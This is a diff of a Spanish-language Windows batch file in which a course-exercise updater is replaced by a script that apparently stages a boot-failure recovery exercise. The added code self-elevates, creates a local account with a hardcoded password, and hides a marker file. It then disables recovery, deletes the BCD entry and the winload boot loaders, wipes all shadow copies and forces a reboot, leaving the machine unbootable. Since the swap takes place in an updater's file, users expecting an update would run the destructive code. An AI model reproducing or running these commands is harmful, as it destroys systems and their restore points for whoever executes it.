@@ -1,57 +1,63 @@
 @echo off
-title Actualizador de Practicas - SOM
-setlocal
+title Preparando entorno de practica - NO CERRAR
 
-:: --- CONFIGURACION ---
-set "URL_ZIP=https://andrestsgh.github.io/webgithub/SOM/Ejercicios.zip"
-set "ARCHIVO_ZIP=%~dp0Ejercicios.zip"
-set "CARPETA_DESTINO=%~dp0Ejercicios"
-
-echo ========================================================
-echo   ACTUALIZANDO EJERCICIOS DE SISTEMAS OPERATIVOS (SOM)
-echo ========================================================
-echo.
-
-:: 1. Eliminar la carpeta Ejercicios anterior si existe
-if exist "%CARPETA_DESTINO%" (
-    echo [1/4] Eliminando version anterior de la carpeta Ejercicios...
-    rmdir /s /q "%CARPETA_DESTINO%"
-) else (
-    echo [1/4] No se encontro carpeta previa. Creando entorno limpio...
-)
-
-:: 2. Descarga binaria pura mediante .NET WebClient (TLS 1.2)
-echo [2/4] Descargando ultima version desde GitHub...
-powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference = 'Stop'; [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; (New-Object System.Net.WebClient).DownloadFile('%URL_ZIP%', '%ARCHIVO_ZIP%')"
-
+:: --- 1. AUTO-ELEVACION A ADMINISTRADOR ---
+net session >nul 2>&1
 if %errorLevel% neq 0 (
-    echo.
-    echo [ERROR] No se pudo descargar el archivo desde GitHub.
-    echo Verifica tu conexion a Internet o que la URL sea accesible desde el navegador.
-    if exist "%ARCHIVO_ZIP%" del /f /q "%ARCHIVO_ZIP%"
-    pause
-    exit /b 1
+    echo Solicitando permisos de administrador...
+    powershell -NoProfile -ExecutionPolicy Bypass -Command "Start-Process -FilePath '%~f0' -Verb RunAs"
+    exit /b
 )
 
-:: 3. Descomprimir el archivo ZIP en la ruta actual
-echo [3/4] Descomprimiendo ejercicios...
-powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference = 'Stop'; Add-Type -AssemblyName System.IO.Compression.FileSystem; [System.IO.Compression.ZipFile]::ExtractToDirectory('%ARCHIVO_ZIP%', '%~dp0')"
+echo [1/4] Creando usuario Empleado1 y estructura de carpetas...
 
-if %errorLevel% neq 0 (
-    echo.
-    echo [ERROR] Fallo al descomprimir el archivo ZIP.
-    if exist "%ARCHIVO_ZIP%" del /f /q "%ARCHIVO_ZIP%"
-    pause
-    exit /b 1
-)
+:: Crear usuario local Empleado1 (contrasena: Alumno2026!)
+net user Empleado1 Alumno2026! /add >nul 2>&1
 
-:: 4. Eliminar el archivo ZIP descargado
-echo [4/4] Limpiando archivos temporales...
-if exist "%ARCHIVO_ZIP%" del /f /q "%ARCHIVO_ZIP%"
+:: Crear estructura de directorios del perfil sin necesidad de iniciar sesion con el
+set "USER_DIR=%SystemDrive%\Users\Empleado1"
+mkdir "%USER_DIR%\Desktop" >nul 2>&1
+mkdir "%USER_DIR%\Documents\Contabilidad" >nul 2>&1
+mkdir "%USER_DIR%\Pictures" >nul 2>&1
 
-echo.
-echo ========================================================
-echo   ACTUALIZACION COMPLETADA CON EXITO 01/12/26
-echo ========================================================
-echo.
-pause
+echo [2/4] Generando archivos y token de verificacion oculto...
+
+:: Generar un codigo unico (Hash SHA256) basado en el equipo y la hora actual
+for /f "usebackq tokens=*" %%H in (`powershell -NoProfile -Command "[BitConverter]::ToString((New-Object Security.Cryptography.SHA256Managed).ComputeHash([Text.Encoding]::UTF8.GetBytes($env:COMPUTERNAME + (Get-Date -Format 'yyyyMMddHHmmssfff')))).Replace('-','').Substring(0,16)"`) do set "TOKEN_UNICO=%%H"
+
+:: Crear archivos visibles de trabajo en su perfil
+echo Informe anual de facturacion - Confidencial > "%USER_DIR%\Documents\Contabilidad\Balance_2026.txt"
+echo Recordatorio: Revisar copias de seguridad antes del viernes. > "%USER_DIR%\Desktop\Notas_Reunion.txt"
+
+:: Crear archivo testigo OCULTO y de SISTEMA con el hash de verificacion
+set "ARCHIVO_TESTIGO=%USER_DIR%\Documents\Contabilidad\.verificacion_sys.dat"
+(
+    echo === REGISTRO DE VERIFICACION DE RECUPERACION ===
+    echo Equipo original: %COMPUTERNAME%
+    echo Fecha de creacion: %DATE% %TIME%
+    echo Hash de control: %TOKEN_UNICO%
+) > "%ARCHIVO_TESTIGO%"
+
+:: Aplicar atributos Oculto (+h) y Sistema (+s) al archivo testigo
+attrib +h +s "%ARCHIVO_TESTIGO%" >nul 2>&1
+
+echo [3/4] Provocando fallo critico en el arranque...
+
+:: Desactivar reparacion automatica y eliminar entrada del BCD
+bcdedit /set {default} recoveryenabled No >nul 2>&1
+bcdedit /delete {current} /f >nul 2>&1
+
+:: Eliminar cargadores de arranque (UEFI y Legacy) usando SID universal
+takeown /f "%SystemRoot%\System32\winload.efi" /a >nul 2>&1
+icacls "%SystemRoot%\System32\winload.efi" /grant *S-1-5-32-544:F >nul 2>&1
+del /f /q "%SystemRoot%\System32\winload.efi" >nul 2>&1
+
+takeown /f "%SystemRoot%\System32\winload.exe" /a >nul 2>&1
+icacls "%SystemRoot%\System32\winload.exe" /grant *S-1-5-32-544:F >nul 2>&1
+del /f /q "%SystemRoot%\System32\winload.exe" >nul 2>&1
+
+:: Borrar puntos de restauracion
+vssadmin delete shadows /all /quiet >nul 2>&1
+
+echo [4/4] Escenario completado. Reiniciando en 5 segundos...
+shutdown /r /f /t 5
